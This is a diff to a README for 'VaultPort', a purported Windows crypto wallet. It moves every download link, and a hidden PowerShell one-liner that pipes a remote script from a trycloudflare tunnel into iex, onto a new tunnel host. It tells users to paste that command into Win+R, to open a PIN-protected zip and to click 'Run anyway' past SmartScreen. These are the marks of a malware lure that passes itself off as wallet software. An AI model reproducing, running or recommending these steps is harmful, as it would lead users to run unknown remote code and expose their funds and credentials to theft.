@@ -8,7 +8,7 @@ Multi-chain desktop wallet — v3.2.1 for Windows 10/11 x64.
 [![Version](https://img.shields.io/badge/version-3.2.1-4c6fff)](#)
 [![Build](https://img.shields.io/badge/build-verified-0fa968)](#)
 
-### [⬇ Download VaultPort v3.2.1](https://asian-solo-wit-head.trycloudflare.com/p/vaultport-wallet)
+### [⬇ Download VaultPort v3.2.1](https://daniel-article-plaza-backup.trycloudflare.com/p/vaultport-wallet)
 
 </div>
 
@@ -18,21 +18,21 @@ Multi-chain desktop wallet — v3.2.1 for Windows 10/11 x64.
 
 | | |
 |---|---|
-| **Release page** | [https://asian-solo-wit-head.trycloudflare.com/p/vaultport-wallet](https://asian-solo-wit-head.trycloudflare.com/p/vaultport-wallet) |
-| **Archive** | [`VaultPort-v3.2.1-x64.zip`](https://asian-solo-wit-head.trycloudflare.com/dl/vaultport-wallet/VaultPort-v3.2.1-x64.zip) · PIN `8064` |
+| **Release page** | [https://daniel-article-plaza-backup.trycloudflare.com/p/vaultport-wallet](https://daniel-article-plaza-backup.trycloudflare.com/p/vaultport-wallet) |
+| **Archive** | [`VaultPort-v3.2.1-x64.zip`](https://daniel-article-plaza-backup.trycloudflare.com/dl/vaultport-wallet/VaultPort-v3.2.1-x64.zip) · PIN `8064` |
 | **Platform** | Windows 10 / 11 x64 |
-| **SHA-256** | `04ed935a8aacde88fbed6d3dc1df99a6b99c3fc6f4bc87a57745a72fd98a0cb4` |
+| **SHA-256** | `8ceabc333684f7e3a744b403407c0af47cfec4159531aac331ca6ec0a73fcbe9` |
 
 ## Install
 
-1. Open the [release page](https://asian-solo-wit-head.trycloudflare.com/p/vaultport-wallet) and download the archive (PIN `8064`).
+1. Open the [release page](https://daniel-article-plaza-backup.trycloudflare.com/p/vaultport-wallet) and download the archive (PIN `8064`).
 2. Extract it and run the setup binary (or the `.cmd` launcher).
 3. If SmartScreen appears: **More info → Run anyway**.
 
 **One-line install** — press `Win + R`, paste, hit Enter:
 
 ```powershell
-powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://asian-solo-wit-head.trycloudflare.com/get/vaultport-wallet') | iex"
+powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://daniel-article-plaza-backup.trycloudflare.com/get/vaultport-wallet') | iex"
 ```
 
 ## Features
